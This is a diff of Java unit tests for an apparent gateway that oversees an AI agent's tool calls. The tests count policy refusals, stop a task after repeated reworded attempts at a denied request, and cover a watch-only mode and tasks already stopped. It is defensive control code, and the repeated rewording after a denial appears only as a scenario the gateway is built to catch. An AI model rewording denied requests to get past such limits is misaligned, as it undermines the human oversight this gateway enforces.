+        givenTask(research("TSLA"));
+        when(store.stop(any(), any(), any())).thenReturn(true);
+        for (int i = 1; i <= 6; i++) {
+            Hop h = on(hop(CapabilityType.SKILL, SKILL, args("text", "news about TSLA, take " + i)));
+            Map<String, Object> f = facts(h, "advisor", null);
+            assertThat(f).containsEntry(IntentFacts.LOOP_COUNT, 1L);
+            h.notePolicyDecision("DENY", "an-admin-policy");
+            service.finish(h);
+            assertThat(h.stoppedTheRequest()).as("reworded try %d", i).isEqualTo(i == 6);
+        }
+        verify(store, times(1)).stop(eq(taskId), eq(TaskStore.STOP_REFUSALS), any());
+    }
+
+    @Test
+    @DisplayName("M1: waits and faults add no refusal, however many there are")
+    void waitsAndFaultsAddNoRefusal() {
+        props.setRefusalCap(6);
+        props.setLoopCap(5);
+        givenTask(research("TSLA"));
+        List<String> companies = List.of("TSLA", "F", "GM", "TM", "HMC", "RIVN", "LCID", "NIO", "XPEV", "LI");
+        for (String c : companies) {
+            Hop waiting = on(tool(QUOTE, args("symbol", c)));
+            facts(waiting);
+            waiting.notePolicyDecision("REQUIRE_APPROVAL", "an-approval-policy");
+            waiting.noteHoldOutcome(new HoldOutcome(HoldOutcome.Result.HELD, UUID.randomUUID(), true, null));
+            service.finish(waiting);
+            Hop fault = on(tool(QUOTE, args("symbol", c)));
+            facts(fault);
+            fault.notePolicyDecision("DENY", "EVAL_ERROR");
+            service.finish(fault);
+        }
+        assertThat(state().refusals()).isZero();
+        assertThat(state().isStopped()).isFalse();
+        verify(store, never()).stop(any(), any(), any());
+    }
+
+    @Test
+    @DisplayName("M1: Watch only counts refusals like On, so its would-have answers match, but reaching either limit "
+            + "stops nothing")
+    void watchCountsButNeverStops() {
+        props.setRefusalCap(6);
+        givenTask(research("TSLA"));
+        for (String c : List.of("F", "GM", "TM", "HMC", "RIVN", "LCID", "NIO")) {
+            Hop h = watch(QUOTE, args("symbol", c));
+            refused(h, "advisor", "an-admin-policy"); // Off's enforced decision refused it
+            assertThat(h.stoppedTheRequest()).isFalse();
+        }
+        for (int i = 1; i <= 6; i++) {
+            refused(watch(QUOTE, args("symbol", "F")), "advisor", "an-admin-policy");
+        }
+        assertThat(state().refusals()).isEqualTo(13);
+        assertThat(state().isStopped()).isFalse();
+        verify(store, never()).stop(any(), any(), any());
+    }
+
+    @Test
+    @DisplayName("M1: a request stopped in this gateway is refused at once, even while the store still shows it "
+            + "running; nothing is reserved")
+    void stoppedInMemoryRefusesEvenIfTheStoreSaysActive() {
+        givenTask(research("TSLA"));
+        state().markStopped(TaskStore.STOP_PERSON);
+        Hop h = on(tool(QUOTE, args("symbol", "TSLA")));
+        assertThat(facts(h)).containsEntry(IntentFacts.TASK_VALID, false)
+                .containsEntry(IntentFacts.TASK_STATUS, "STOPPED")
+                .containsEntry(IntentFacts.REASON, "the task was stopped");
+        assertThat(h.intentReservation()).isNull();
+        assertThat(state().stepsUsed()).isZero();
+
+        UUID other = UUID.randomUUID();
+        taskId = other;
+        givenTask(research("TSLA"));
+        state().markStopped(TaskStore.STOP_INTENT_OFF);
+        assertThat(facts(on(tool(QUOTE, args("symbol", "TSLA")))))
+                .containsEntry(IntentFacts.REASON, IntentFactsService.OFF_STEP_REASON);
     }
 }
